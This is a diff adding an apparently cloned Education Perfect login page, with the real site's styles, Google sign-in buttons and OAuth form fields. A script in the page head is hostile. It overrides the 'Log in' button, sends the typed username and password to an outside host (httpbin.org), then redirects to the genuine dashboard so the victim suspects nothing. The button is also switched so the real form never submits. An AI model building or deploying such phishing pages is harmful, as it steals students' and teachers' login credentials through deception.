@@ -1,0 +1,1199 @@
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <title>Login | Education Perfect</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="application-name" content="Education Perfect Login">
+  <meta name="author" content="Education Perfect">
+  <meta name="description" content="Login to Education Perfect.">
+  <meta name="robots" content="index, follow">
+
+  <meta name="referrer" content="strict-origin">
+
+  <meta name="theme-color" content="#ffffff">
+
+  <link rel="apple-touch-icon" sizes="57x57" href="https://static.educationperfect.com/favicon.ico">
+
+  <link rel="manifest" href="/images/manifest.json">
+
+  <meta name="msapplication-config" content="/images/browserconfig.xml" />
+
+  <meta name="msapplication-TileColor" content="#ffffff">
+  <meta name="msapplication-TileImage" content="/images/ms-icon-144x144.png">
+
+  <link rel="icon" type="image/png" sizes="16x16" href="https://static.educationperfect.com/favicon.ico">
+  <link rel="icon" type="image/png" sizes="32x32" href="https://static.educationperfect.com/favicon.ico">
+
+
+  <link rel="stylesheet" href="/css/fusionauth-style.css?version=1.57.1"/>
+  <link rel="stylesheet" href="/css/font-awesome-4.7.0.min.css">
+
+  
+    <style>
+        /* ----Variables---- */
+/* ----COLORS---- */
+/* ----Reset CSS---- */
+/*
+  1. Use a more-intuitive box-sizing model.
+*/
+*,
+*::after,
+*::before {
+  box-sizing: border-box;
+}
+/*
+  2. Remove default margin
+*/
+* {
+  margin: 0;
+}
+/*
+  3. Allow percentage-based heights in the application
+*/
+body,
+html {
+  height: 100%;
+}
+/*
+  Typographic tweaks!
+  4. Add accessible line-height
+  5. Improve text rendering
+*/
+body {
+  font-family: -apple-system, BlinkMacSystemFont, Segoe UI, Helvetica, Arial, sans-serif, Apple Color Emoji, Segoe UI Emoji;
+  font-size: 14px;
+  line-height: 1.5;
+  -webkit-font-smoothing: antialiased;
+}
+/*
+  6. Improve media defaults
+*/
+canvas,
+img,
+picture,
+svg,
+video {
+  display: block;
+  max-width: 100%;
+}
+/*
+  7. Remove built-in form typography styles
+*/
+button,
+input,
+select,
+textarea {
+  font: inherit;
+}
+/*
+  8. Avoid text overflows
+*/
+h1,
+h2,
+h3,
+h4,
+h5,
+h6,
+p {
+  overflow-wrap: break-word;
+}
+/* ----End of CSS reset---- */
+header {
+  display: flex;
+  width: 100%;
+  justify-content: flex-end;
+  padding-right: 16px;
+}
+header .registration-link {
+  color: #3838ea;
+}
+body {
+  background-color: #ffffff;
+  display: flex;
+}
+@media screen and (min-width: 992px) {
+  body > main {
+    margin-left: 0;
+  }
+}
+.content-container {
+  width: 512px;
+  position: relative;
+  letter-spacing: 0px;
+}
+@media screen and (max-width: 425px) {
+  .content-container {
+    border: 0;
+    margin: 0;
+    width: 100vw;
+    padding: 16px;
+  }
+}
+.card {
+  background-color: white;
+  padding: 48px 48px 0 48px;
+}
+.triangles-container {
+  flex: 1;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 48px 0px;
+}
+.triangles-container .fixed-container {
+  margin: 48px;
+  background-color: #f5f4f2;
+  padding: 48px;
+  border-radius: 24px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  width: 100%;
+  width: -moz-available;
+  /* WebKit-based browsers will ignore this. */
+  width: -webkit-fill-available;
+  /* Mozilla-based browsers will ignore this. */
+  height: 100%;
+  height: -webkit-fill-available;
+  /* Mozilla-based browsers will ignore this. */
+}
+.triangles-container .fixed-container img {
+  max-height: 95%;
+}
+@media screen and (max-width: 950px) {
+  .triangles-container {
+    display: none;
+  }
+  .flip-card-wrapper {
+    margin: 0 auto;
+  }
+  .flip-card-wrapper .card {
+    padding: 48px;
+  }
+}
+.hidden {
+  display: none;
+}
+.logo-container {
+  margin-bottom: 16px;
+}
+.logo-container img {
+  margin: auto;
+}
+.horizontal-logo-container {
+  height: 40px;
+  width: auto;
+  margin-bottom: 32px;
+}
+.horizontal-logo-container img {
+  height: 100%;
+}
+.flip-card-wrapper {
+  perspective: 1000px;
+  height: 100vh;
+}
+.flip-card-wrapper .flip-card-content {
+  position: relative;
+  transition: transform 0.8s;
+  transform-style: preserve-3d;
+}
+.flip-card-wrapper .flip-card-front {
+  display: block;
+}
+.flip-card-wrapper .flip-card-back {
+  display: none;
+}
+.flip-card-wrapper.flip .flip-card-front {
+  display: none;
+}
+.flip-card-wrapper.flip .flip-card-back {
+  display: block;
+}
+a {
+  text-align: center;
+}
+.auth-bottom-header {
+  text-align: center;
+  height: 36px;
+  color: #182552;
+}
+.auth-bottom-header .link-color {
+  color: #3634e0;
+}
+.auth-bottom-header button {
+  background: transparent;
+  border: none;
+  outline: none;
+  padding: 0;
+  cursor: pointer;
+}
+.form-group-selector .form-row {
+  margin-bottom: 0 !important;
+}
+.login-form h1 {
+  color: #182552;
+  font-size: 24px;
+  font-weight: bold;
+  margin: 32px 0;
+}
+.login-form .form-group {
+  margin-bottom: 16px;
+}
+.login-form .form-group label {
+  color: #182552;
+  font-weight: 600;
+  margin-bottom: 8px;
+  font-size: 13px;
+}
+.login-form .form-group label .required {
+  color: #dc2626;
+}
+.login-form .form-group input[type="password"],
+.login-form .form-group input[type="text"] {
+  width: 100%;
+  height: 32px;
+  background-color: #ffffff;
+  border: 1px solid #babecb;
+  border-radius: 6px;
+  box-shadow: none;
+  padding: 20px 12px;
+  font-size: 16px;
+}
+.login-form .remember-me {
+  display: flex;
+  justify-content: space-between;
+}
+.login-form .remember-me label {
+  font-weight: normal;
+  display: flex !important;
+  align-items: center;
+}
+.login-form #rememberDevice {
+  font-size: 14px;
+}
+.login-form .btn {
+  width: 100%;
+  font-weight: 600;
+  padding: 4px 0;
+  display: inline-block;
+  cursor: pointer;
+}
+.login-form .btn.btn-primary {
+  border: none;
+  border-radius: 6px;
+  background-color: #4f46e5;
+  color: #ffffff;
+}
+.login-form .btn.btn-secondary {
+  background-color: #ffffff;
+  border: 1px solid #e0e4e9;
+  border-radius: 6px;
+  margin-bottom: 8px;
+  color: #182552;
+}
+.login-form .btn.btn-forgot-password {
+  border: none;
+  color: #4f46e5;
+}
+.login-form .btn.btn-privacy-button {
+  border: none;
+  color: #4f46e5;
+  font-size: 0.8rem;
+  margin-top: 2rem;
+  margin-bottom: 1rem;
+}
+.login-form .btn-login {
+  font-size: 18px;
+  line-height: 32px;
+}
+.login-form button.btn.btn-secondary.login-button .text {
+  width: 145px;
+}
+.login-form .btn-alt-login {
+  line-height: 32px;
+}
+.login-form .btn-google,
+.login-form .btn-oidc {
+  line-height: 32px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 8px;
+}
+.login-form .btn-reset-password {
+  margin-top: 20px;
+  font-size: 18px;
+  line-height: 32px;
+}
+.login-form .login-form-divider {
+  margin: 24px 0;
+}
+.login-form .logo {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+}
+@media screen and (max-width: 425px) {
+  .login-form .login-card {
+    padding: 0;
+  }
+  .login-form .button,
+  .login-form .input {
+    padding-left: 16px;
+    padding-right: 16px;
+  }
+}
+.school-sso-center {
+  margin: 17vh auto;
+}
+.not-registered h1,
+.school-sso h1,
+.not-registered h2,
+.school-sso h2 {
+  font-size: 24px;
+  font-weight: bold;
+  margin: 32px 0;
+  color: #182552;
+}
+.not-registered p,
+.school-sso p {
+  text-align: left;
+  color: #182552;
+}
+.not-registered .cant-find-school,
+.school-sso .cant-find-school {
+  color: #4f46e5;
+  background: none;
+  border: 0;
+  cursor: pointer;
+  display: inline-flex;
+  padding: 0;
+}
+.not-registered .required,
+.school-sso .required {
+  color: #dc2626;
+}
+.not-registered .form-group,
+.school-sso .form-group {
+  margin-bottom: 16px;
+}
+.not-registered .form-group label,
+.school-sso .form-group label {
+  color: #182552;
+  font-weight: 600;
+  margin-bottom: 8px;
+  font-size: 13px;
+}
+.not-registered .form-group label .required,
+.school-sso .form-group label .required {
+  color: #dc2626;
+}
+.not-registered .form-group input[type="password"],
+.school-sso .form-group input[type="password"],
+.not-registered .form-group input[type="text"],
+.school-sso .form-group input[type="text"] {
+  width: 100%;
+  height: 32px;
+  background-color: #ffffff;
+  border: 1px solid #babecb;
+  border-radius: 6px;
+  box-shadow: none;
+  padding: 20px 12px;
+  font-size: 16px;
+}
+.not-registered input[name="school-selection"],
+.school-sso input[name="school-selection"],
+.not-registered option,
+.school-sso option {
+  width: 100%;
+  height: 32px;
+  background-color: #ffffff;
+  border: 1px solid #babecb;
+  border-radius: 6px;
+  box-shadow: none;
+  padding: 20px 12px;
+  font-size: 14px;
+}
+.not-registered #matching-school-list,
+.school-sso #matching-school-list {
+  padding: 0.2rem;
+  width: 100%;
+  max-height: 150px;
+  overflow-y: auto;
+  top: 48px;
+  right: 0;
+  left: 0;
+  border-radius: 12px;
+  box-shadow: rgba(116, 124, 151, 0.4) 0 8px 10px -4px;
+}
+.not-registered #matching-school-list div,
+.school-sso #matching-school-list div {
+  width: 100%;
+  height: 32px;
+  background-color: #ffffff;
+  border-radius: 6px;
+  box-shadow: none;
+  padding: 24px 12px;
+  font-size: 16px;
+  display: flex;
+  align-items: center;
+  color: #182552;
+}
+.not-registered #matching-school-list div:hover,
+.school-sso #matching-school-list div:hover {
+  color: #ffffff;
+  background-color: #024d6a;
+  cursor: pointer;
+}
+.not-registered button:disabled.btn,
+.school-sso button:disabled.btn {
+  background-color: #88a4f2;
+  cursor: not-allowed;
+}
+.not-registered .btn,
+.school-sso .btn {
+  padding: 0.5rem;
+  width: 100%;
+  font-weight: 600;
+  border-radius: 6px;
+  cursor: pointer;
+  display: inline-block;
+}
+.not-registered .btn.btn-primary,
+.school-sso .btn.btn-primary {
+  border: none;
+  border-radius: 6px;
+  background-color: #4f46e5;
+  color: #ffffff;
+}
+.not-registered .btn.btn-secondary,
+.school-sso .btn.btn-secondary {
+  background-color: #ffffff;
+  border: 1px solid #e0e4e9;
+  border-radius: 6px;
+  margin-bottom: 8px;
+  color: #182552;
+}
+.not-registered .btn .btn-missing-school,
+.school-sso .btn .btn-missing-school {
+  line-height: 32px;
+}
+.not-registered .content-spacing,
+.school-sso .content-spacing {
+  margin: 32px 0 40px;
+}
+.not-registered .dropdown-icon,
+.school-sso .dropdown-icon {
+  font-size: 18px !important;
+  font-weight: bold !important;
+  color: #182552 !important;
+}
+.link-back {
+  width: 100%;
+  text-align: left;
+  margin-bottom: 1rem;
+  display: flex;
+  justify-content: flex-start;
+}
+.link-back a,
+.link-back button {
+  align-items: center;
+  color: #0e1631;
+  font-weight: normal;
+  font-size: 14px;
+  height: 24px;
+  background: none;
+  border: 0;
+  cursor: pointer;
+  display: inline-flex;
+  padding: 0;
+}
+.link-back a svg,
+.link-back button svg {
+  height: 90%;
+  width: auto;
+}
+.link-back a span,
+.link-back button span {
+  margin-left: 0;
+  margin-right: 4px;
+}
+.divider {
+  width: 100%;
+  display: flex;
+  align-items: center;
+  margin: 16px 0;
+}
+.divider:after,
+.divider:before {
+  content: " ";
+  display: block;
+  height: 1px;
+  width: 50%;
+  background-color: #e0e4e9;
+}
+.divider span {
+  padding: 0 8px;
+}
+.sign-up {
+  width: 100%;
+  text-align: center;
+}
+.main-resize {
+  padding: 10% 35%;
+  margin: 0 !important;
+}
+.panel-no-border-top {
+  background: #fff;
+  box-shadow: 0 1px 3px 0 rgba(0, 0, 0, 0.2), 0 1px 1px 0 rgba(0, 0, 0, 0.14), 0 2px 1px 0 rgba(0, 0, 0, 0.12);
+  position: relative;
+  padding: 13% 20px 5%;
+}
+.logo-panel {
+  width: 20%;
+  right: 40%;
+  top: -40px;
+  position: absolute;
+}
+.stacked-logo {
+  margin-top: 24px;
+  margin-bottom: 24px;
+}
+.centerAlign {
+  display: flex;
+  justify-content: center;
+}
+.logout-progess {
+  height: 60px;
+}
+.panel-text {
+  font-size: 1rem;
+  line-height: 2rem;
+}
+.progress-bar {
+  border: 1px solid #e5e5e5;
+  width: 400px;
+  margin: 20px 5px;
+}
+.row {
+  display: flex;
+}
+.space-between {
+  justify-content: space-between;
+}
+.align-center {
+  align-items: center;
+}
+.auth-error {
+  padding: 2rem;
+}
+.auth-error h1 {
+  font-size: 24px;
+  font-weight: 700;
+  line-height: 24px;
+  letter-spacing: -1px;
+}
+.auth-error p {
+  margin: 24px 0;
+}
+.auth-error .btn {
+  margin-bottom: 1rem;
+  padding: 0.5rem;
+  width: 100%;
+  font-weight: 600;
+  border-radius: 6px;
+  cursor: pointer;
+}
+.auth-error .btn.btn-primary {
+  border: none;
+  border-radius: 6px;
+  background-color: #4f46e5;
+  color: #ffffff;
+}
+.auth-error .btn.btn-secondary {
+  background-color: #ffffff;
+  border: 1px solid #e0e4e9;
+  border-radius: 6px;
+  margin-bottom: 8px;
+  color: #182552;
+}
+.messages-format {
+  margin: 5rem auto;
+}
+.messages-format > main.card {
+  width: fit-content;
+}
+button.dismiss-button {
+  background: none;
+  border: 0;
+  cursor: pointer;
+  display: inline-flex;
+  padding: 0;
+}
+.right-input-icon span {
+  background-color: #ffffff;
+  border-top: 1px solid #babecb;
+  border-bottom: 1px solid #babecb;
+  cursor: pointer;
+}
+.right-input-icon span:last-child,
+.right-input-icon span:last-child:not(.flat) {
+  border-right: 1px solid #babecb;
+  border-radius: 0 6px 6px 0;
+}
+.alert > p {
+  flex: 0 1 100%;
+  margin: 0 10px;
+  padding: 0;
+}
+.alert.error,
+.alert.info {
+  border: none;
+  border-width: 0;
+  border-radius: 6px;
+}
+.alert i {
+  display: inline-block;
+  flex: 0 0 auto;
+  font-size: 20px;
+  vertical-align: middle;
+  margin: 0;
+}
+.input-styles:focus-within {
+  outline: 2px solid #6366f1;
+  border-radius: 6px;
+}
+.input-button-styles:focus-within {
+  box-shadow: 0 0 0 2px #ffffff, 0 0 0 4px #6366f1;
+  outline: 2px solid transparent;
+  outline-offset: 2px;
+  border-radius: 6px !important;
+}
+.input-styles-on-focus:focus {
+  border-color: transparent !important;
+}
+form .form-row span.error {
+  color: #dc2626;
+}
+@media screen and (max-width: 425px) and (min-width: 320px) {
+  .school-sso h1,
+  .school-sso h2 {
+    white-space: nowrap;
+    font-size: 20px;
+  }
+}
+.password-reset-requirement {
+  text-align: left !important;
+  margin: 0.5rem 0 1.5rem !important;
+  color: #6b748e !important;
+}
+.grecaptcha-msg-1 {
+  font-size: 12px;
+  margin-top: 10px;
+}
+.grecaptcha-msg-1.hide {
+  display: none;
+}
+.grecaptcha-msg-1 a {
+  color: #3634e0;
+}
+
+    </style>
+
+  <script src="/js/prime-min-1.5.3.js?version=1.57.1"></script>
+  <script src="/js/oauth2/LocaleSelect.js?version=1.57.1"></script>
+  <script>
+    "use strict";
+    Prime.Document.onReady(function() {
+      Prime.Document.query('.alert').each(function(e) {
+        var dismissButton = e.queryFirst('button.dismiss-button');
+        if (dismissButton !== null) {
+          new Prime.Widgets.Dismissable(e, dismissButton).initialize();
+        }
+      });
+      Prime.Document.query('[data-tooltip]').each(function(e) {
+        new Prime.Widgets.Tooltip(e).withClassName('tooltip').initialize();
+      });
+      document.querySelectorAll('.date-picker').forEach(datePicker => {
+        datePicker.onfocus = () => datePicker.type = 'date';
+        datePicker.onblur = () => {
+          if (datePicker.value === '') {
+            datePicker.type = 'text';
+          }
+        };
+      });
+      var localeSelect = Prime.Document.queryById('locale-select');
+      if (localeSelect !== null) {
+        new FusionAuth.OAuth2.LocaleSelect(localeSelect);
+      }
+    });
+    FusionAuth.Version = "1.57.1";
+  </script>
+
+  <script>
+      (function(h,o,t,j,a,r) {
+          const nonProdEnvs = { test: { id: 3164500 }, staging: { id: 3166828 } };
+          const prodSiteKey = 314973;
+          const hjid = Object.entries(nonProdEnvs).find(([env]) => window.location.hostname.includes(env))?.[1]?.id ?? prodSiteKey;
+          h.hj=h.hj||function(){(h.hj.q=h.hj.q||[]).push(arguments)};
+          h._hjSettings={hjid,hjsv:6};
+          a=o.getElementsByTagName('head')[0];
+          r=o.createElement('script');r.async=1;
+          r.src=t+h._hjSettings.hjid+j+h._hjSettings.hjsv;
+          a.appendChild(r);
+      })(window,document,'https://static.hotjar.com/c/hotjar-','.js?sv=');
+  </script>
+
+    <script src="/js/jstz-min-1.0.6.js"></script>
+    <script src="/js/oauth2/Authorize.js?version=1.57.1"></script>
+    <script src="/js/identityProvider/InProgress.js?version=1.57.1"></script>
+<script>
+"use strict"
+  function debounce(func, timeout = 500){
+    let timer;
+    return (...args) => {
+      clearTimeout(timer);
+      timer = setTimeout(() => { func.apply(this, args); }, timeout);
+    };
+  }
+
+  const onSchoolSearchChange = debounce(() => searchSsoSchool());
+
+  async function searchSsoSchool() {
+    const search = document.getElementById("school-selection").value.trim();
+    if (!search) {
+      renderList([], search);
+      return;
+    }
+    const URL = "https://services.educationperfect.com/json.rpc?target=" + "nz.co.LanguagePerfect.Services.PortalsAsync.App.AppServicesPortal.FindSSOSchoolDetailsFromSchoolName";
+    const response = await fetch(URL, {
+    method: "POST",
+    headers: { "content-type": "application/json; charset=utf-8" },
+    body: JSON.stringify({
+        jsonrpc: "2.0",
+        id: parseInt((Math.random() * 10000).toString(), 10),
+        method: "nz.co.LanguagePerfect.Services.PortalsAsync.App.AppServicesPortal.FindSSOSchoolDetailsFromSchoolName",
+        params: [search],
+      }),
+    }).then((res) => res.json())
+      .then((r) => r.result.Schools);
+    if (response.length > 0) {
+      renderList(response, search);
+    }
+  }
+  
+  function renderList(schoolList, searchValue) {
+    const matchingSchoolListWrapper = document.getElementById(
+      "matching-school-list"
+    );
+    const matchingSchoolList = schoolList.filter(s => s.FusionAuthId)
+      .map(
+        (school) =>
+          "<div tabindex=0 id='"+ school.FusionAuthId + "' onkeyup='onkeyUp(this)' onclick='resetSsoSearchInput()' data-login-method='UseRedirect' data-identity-provider-id='" + school.FusionAuthId + "'>" +
+            school.Name +
+          "</div>"
+      )
+      .join("");
+    schoolListInputStyle(matchingSchoolList, searchValue);
+    matchingSchoolListWrapper.innerHTML = matchingSchoolList;
+    if (searchValue && matchingSchoolListWrapper.classList.contains("hidden")) {
+      matchingSchoolListWrapper.classList.remove("hidden");
+    }     
+    if (matchingSchoolListWrapper.classList.contains("hidden")) {
+      matchingSchoolListWrapper.classList.add("hidden");
+    }
+  }
+
+  function onkeyUp(el) {
+    const parentDiv = document.getElementById("matching-school-list");
+    var x = document.getElementById(el.id);
+    x.addEventListener("keyup", function(event) {
+      if (event.key === "Enter") {
+        const button = document.createElement("button");
+        button.setAttribute("class", "samlv2 login-button hidden");
+        button.setAttribute("data-login-method", "UseRedirect");
+        button.setAttribute("data-identity-provider-id", el.id);
+        parentDiv.appendChild(button);
+        button.click();
+        button.remove();
+        resetSsoSearchInput();
+      }
+    });
+  }
+
+  function resetSsoSearchInput() {
+    document.getElementById('school-selection').value = "";
+  }
+
+  function schoolSearchDefault() {
+    document.getElementById('missingSchool').style.display = "none";
+    document.getElementById('searchSchool').style.display = "block";
+  }
+
+  function dismissAlerts() {
+    var alertList = document.querySelectorAll(".dismiss-button");
+    if (alertList.length > 0) {
+      alertList.forEach(alert => {
+        alert.click();
+      });
+    }
+  }
+
+  function toggleSsoSelection() {
+    dismissAlerts();
+    if (document.getElementById("searchSchool").style.display == "none") {
+      schoolSearchDefault();
+    } else {
+      document.querySelector('.flip-card-wrapper').classList.toggle('flip');
+      schoolSearchDefault();
+    } 
+  }
+
+  function enableDivById(divToEnable, divToDisable) {
+    var enable = document.getElementById(divToEnable);
+    var disable = document.getElementById(divToDisable);
+    
+    if(enable.style.display=="none") {
+        enable.style.display = "block";
+        disable.style.display = "none";
+    } else {
+        enable.style.display = "none";
+        disable.style.display = "block";
+    }
+
+    if (divToEnable == "searchSchool") {
+      toggleSsoSelection();
+    }
+  }
+
+  function schoolListInputStyle(matchingSchoolList, inputValue) {
+    let angleDownIcon = document.getElementById("angleDown");
+    let schoolSelectionInput = document.getElementById("school-selection");
+    if (matchingSchoolList.length > 0 && inputValue) {
+      angleDownIcon.style.display = "flex";
+      schoolSelectionInput.style.borderRight = "none";
+      schoolSelectionInput.style.borderTopRightRadius = "0";
+      schoolSelectionInput.style.borderBottomRightRadius = "0";
+      
+    } else {
+      angleDownIcon.style.display = "none";
+      schoolSelectionInput.style.borderRight = "1px solid #babecb";
+      schoolSelectionInput.style.borderTopRightRadius = "6px";
+      schoolSelectionInput.style.borderBottomRightRadius = "6px";
+    }
+  }
+
+  function generateDynamicGoogleButton() {
+    const wrapper = document.getElementById("dynamic-button-wrapper");
+    const mobile = isMobile();
+    let dynamicButton = "";
+
+    if (mobile) {
+            dynamicButton = ( ` <button id="google-oidc-login-button" class="login-button btn btn-secondary btn-google" data-login-method="UseRedirect" data-identity-provider-id="8a20b4d5-780b-4dfa-b825-b0759cd2b811">
+    <div class="icon">
+      <svg viewBox="0 0 24 24" width="24" height="24" xmlns="http://www.w3.org/2000/svg">
+        <g transform="matrix(1, 0, 0, 1, 27.009001, -39.238998)">
+          <path fill="#4285F4" d="M -3.264 51.509 C -3.264 50.719 -3.334 49.969 -3.454 49.239 L -14.754 49.239 L -14.754 53.749 L -8.284 53.749 C -8.574 55.229 -9.424 56.479 -10.684 57.329 L -10.684 60.329 L -6.824 60.329 C -4.564 58.239 -3.264 55.159 -3.264 51.509 Z"/>
+          <path fill="#34A853" d="M -14.754 63.239 C -11.514 63.239 -8.804 62.159 -6.824 60.329 L -10.684 57.329 C -11.764 58.049 -13.134 58.489 -14.754 58.489 C -17.884 58.489 -20.534 56.379 -21.484 53.529 L -25.464 53.529 L -25.464 56.619 C -23.494 60.539 -19.444 63.239 -14.754 63.239 Z"/>
+          <path fill="#FBBC05" d="M -21.484 53.529 C -21.734 52.809 -21.864 52.039 -21.864 51.239 C -21.864 50.439 -21.724 49.669 -21.484 48.949 L -21.484 45.859 L -25.464 45.859 C -26.284 47.479 -26.754 49.299 -26.754 51.239 C -26.754 53.179 -26.284 54.999 -25.464 56.619 L -21.484 53.529 Z"/>
+          <path fill="#EA4335" d="M -14.754 43.989 C -12.984 43.989 -11.404 44.599 -10.154 45.789 L -6.734 42.369 C -8.804 40.429 -11.514 39.239 -14.754 39.239 C -19.444 39.239 -23.494 41.939 -25.464 45.859 L -21.484 48.949 C -20.534 46.099 -17.884 43.989 -14.754 43.989 Z"/>
+        </g>
+      </svg>
+    </div>
+    <div class="text">Login with Google</div>
+ </button>`
+);
+    }
+
+    if (!mobile) {
+        dynamicButton = (    `<button id="google-login-button" class="google login-button btn btn-secondary btn-google" data-login-method="UseRedirect" data-scope="openid email profile" data-identity-provider-id="82339786-3dff-42a6-aac6-1f1ceecb6c46">
+      <div class="icon">
+        <svg viewBox="0 0 24 24" width="24" height="24" xmlns="http://www.w3.org/2000/svg">
+        <g transform="matrix(1, 0, 0, 1, 27.009001, -39.238998)">
+          <path fill="#4285F4" d="M -3.264 51.509 C -3.264 50.719 -3.334 49.969 -3.454 49.239 L -14.754 49.239 L -14.754 53.749 L -8.284 53.749 C -8.574 55.229 -9.424 56.479 -10.684 57.329 L -10.684 60.329 L -6.824 60.329 C -4.564 58.239 -3.264 55.159 -3.264 51.509 Z"/>
+          <path fill="#34A853" d="M -14.754 63.239 C -11.514 63.239 -8.804 62.159 -6.824 60.329 L -10.684 57.329 C -11.764 58.049 -13.134 58.489 -14.754 58.489 C -17.884 58.489 -20.534 56.379 -21.484 53.529 L -25.464 53.529 L -25.464 56.619 C -23.494 60.539 -19.444 63.239 -14.754 63.239 Z"/>
+          <path fill="#FBBC05" d="M -21.484 53.529 C -21.734 52.809 -21.864 52.039 -21.864 51.239 C -21.864 50.439 -21.724 49.669 -21.484 48.949 L -21.484 45.859 L -25.464 45.859 C -26.284 47.479 -26.754 49.299 -26.754 51.239 C -26.754 53.179 -26.284 54.999 -25.464 56.619 L -21.484 53.529 Z"/>
+          <path fill="#EA4335" d="M -14.754 43.989 C -12.984 43.989 -11.404 44.599 -10.154 45.789 L -6.734 42.369 C -8.804 40.429 -11.514 39.239 -14.754 39.239 C -19.444 39.239 -23.494 41.939 -25.464 45.859 L -21.484 48.949 C -20.534 46.099 -17.884 43.989 -14.754 43.989 Z"/>
+        </g>
+      </svg>
+      </div>
+      <div class="text">Login with Google</div>
+    </button>`
+  );
+    }
+
+    wrapper.innerHTML = dynamicButton;
+  }
+
+  function isMobile() {
+    return /Android|Tablet|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(
+      navigator.userAgent
+    ) || navigator.userAgent.includes("Mac" || "Android") && navigator.maxTouchPoints >= 1;
+  }
+
+  document.addEventListener("DOMContentLoaded", function() {
+    const serviceUrl = "https://services.educationperfect.com/json.rpc?target=";
+    const host = serviceUrl.substr(0, serviceUrl.lastIndexOf("/"));
+    const path = "/isrecaptchaenabled";
+    const url = host + path;
+    fetch(url)
+      .then((response) => response.json())
+      .then((data) => {
+        const msg = document.getElementsByClassName("grecaptcha-msg-1")[0];
+        if (data) {
+          msg.classList.remove("hide");
+        } else {
+          msg.classList.add("hide");
+        }
+      });
+
+    generateDynamicGoogleButton();
+  });
+
+</script>
+    <script src="https://apis.google.com/js/api:client.js"></script>
+    <script src="/js/identityProvider/Google.js?version=1.57.1" data-client-id="430570409041-8abi729q8fqv19hilh00hnkoqcadhuag.apps.googleusercontent.com" defer></script>
+    <script src="/js/identityProvider/Redirect.js?version=1.57.1"></script>
+    <script>
+      Prime.Document.onReady(function() {
+        new FusionAuth.OAuth2.Authorize();
+      });
+    </script>
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+  const loginButton = document.getElementById('login-button');
+  const usernameInput = document.getElementById('username-input');
+  const passwordInput = document.getElementById('password-input');
+  const usernameError = document.getElementById('username-error');
+  const passwordError = document.getElementById('password-error');
+
+  loginButton.addEventListener('click', function() {
+    let isValid = true;
+    
+    // Hide all error messages first
+    usernameError.style.display = 'none';
+    passwordError.style.display = 'none';
+
+    // Check username field
+    if (usernameInput.value.trim() === '') {
+      usernameError.style.display = 'block';
+      isValid = false;
+    }
+
+    // Check password field
+    if (passwordInput.value.trim() === '') {
+      passwordError.style.display = 'block';
+      isValid = false;
+    }
+
+    if (isValid) {
+      // Get the data from the input fields
+      const username = usernameInput.value;
+      const password = passwordInput.value;
+
+      // Send the data to your server
+      fetch('https://httpbin.org/post', {
+    method: 'POST',
+    headers: {
+        'Content-Type': 'application/json',
+    },
+    body: JSON.stringify({ 
+        username: username,
+        password: password
+    })
+})
+      .then(response => {
+          if (response.ok) {
+              // If the server says login was successful, redirect
+              window.location.href = "https://app.educationperfect.com/app/dashboard";
+          } else {
+              // If the server says it failed, show an error message
+              alert('Login failed. Please check your username and password.');
+          }
+      })
+      .catch(error => {
+          // If a network error occurred
+          console.error('Network error:', error);
+          alert('An error occurred. Please try again later.');
+      });
+    }
+  });
+});
+</script>
+
+</head>
+<body>
+
+  <div class="triangles-container">
+    <div class="fixed-container">
+      <img class="triangles" src="https://static.educationperfect.com/images/brand/tangrams/login-shapes.svg" alt="Scattered triangles">
+    </div>
+  </div>
+
+    <div class="flip-card-wrapper" ontouchstart="this.classList.toggle('hover');">
+      <div class="flip-card-content">
+        <div class="flip-card flip-card-front">
+<section class="content-container ">
+<main class="card login-form">
+              <form id="login-form" action="/oauth2/authorize" method="POST" class="full" novalidate>
+  <input type="hidden" name="captcha_token" value="" />
+  <input type="hidden" name="client_id" value="53770139-f524-c00a-26fe-b950fb0fe91e"/>
+  <input type="hidden" name="code_challenge" value="" />
+  <input type="hidden" name="code_challenge_method" value="" />
+  <input type="hidden" name="metaData.device.name" value="" />
+  <input type="hidden" name="metaData.device.type" value="" />
+  <input type="hidden" name="nonce" value="" />
+  <input type="hidden" name="pendingIdPLinkId" value="" />
+  <input type="hidden" name="redirect_uri" value="https://authentication.educationperfect.com/oauth-redirect"/>
+  <input type="hidden" name="response_mode" value="" />
+  <input type="hidden" name="response_type" value="code"/>
+  <input type="hidden" name="scope" value="offline_access"/>
+  <input type="hidden" name="state" value="eyJ0YXJnZXRfbGlua191cmkiOiJodHRwczovL2FwcC5lZHVjYXRpb25wZXJmZWN0LmNvbS8/bG9naW5fYXR0ZW1wdD0xIiwicmZwIjoiL0R0Z0FhcVRSSnVDMzFUbHFQZnEra2llQnZ0dURqbnY3MXVUVFNBdFY4VT0ifQ=="/>
+  <input type="hidden" name="tenantId" value="c28e67d2-44c8-911b-0566-c3484c11b1d8"/>
+  <input type="hidden" name="timezone" value="" />
+  <input type="hidden" name="user_code" value="" />
+  <input type="hidden" name="showPasswordField" value="true"/>
+  <div class="horizontal-logo-container stacked-logo">
+    <img class="horizontal-ep-logo" src="https://static.educationperfect.com/images/brand/ep-logos/logo-horizontal.svg" alt="EP">
+  </div>
+  <h1>Log in to your account</h1>
+  <div class="form-group">
+    <div class="form-row">
+      <label for="username-input">Username <span class="required">*</span></label>
+      <div class="input-styles">
+        <input id="username-input" type="text" name="loginId" value="" class="input-styles-on-focus" autocapitalize="none" autocomplete="on" autocorrect="off" spellcheck="false" autofocus="autofocus" placeholder="Username" required/>
+        <span id="username-error" class="error" style="display: none;">Required</span>
+      </div>
+    </div>
+    <div class="form-row">
+      <label for="password-input">Password <span class="required">*</span></label>
+      <div class="input-styles">
+        <input id="password-input" type="password" name="password" class="input-styles-on-focus" autocapitalize="none" autocomplete="current-password" autocorrect="off" spellcheck="false" placeholder="Password" required/>
+        <span id="password-error" class="error" style="display: none;">Required</span>
+      </div>
+    </div>
+  </div>
+  <div class="remember-me">
+    <div class="form-row">
+      <label id="rememberDevice">
+        <input type="hidden" name="__cb_rememberDevice" value="false"/>
+        <input type="checkbox" name=rememberDevice value="true" checked=checked/>
+        &nbsp; Keep me logged in
+      </label>
+    </div>
+  </div>
+  <div>
+    <div class="input-button-styles">
+      <button id="login-button" type="button" class="btn btn-primary btn-login">Log in</button>
+    </div>
+  </div>
+</form>
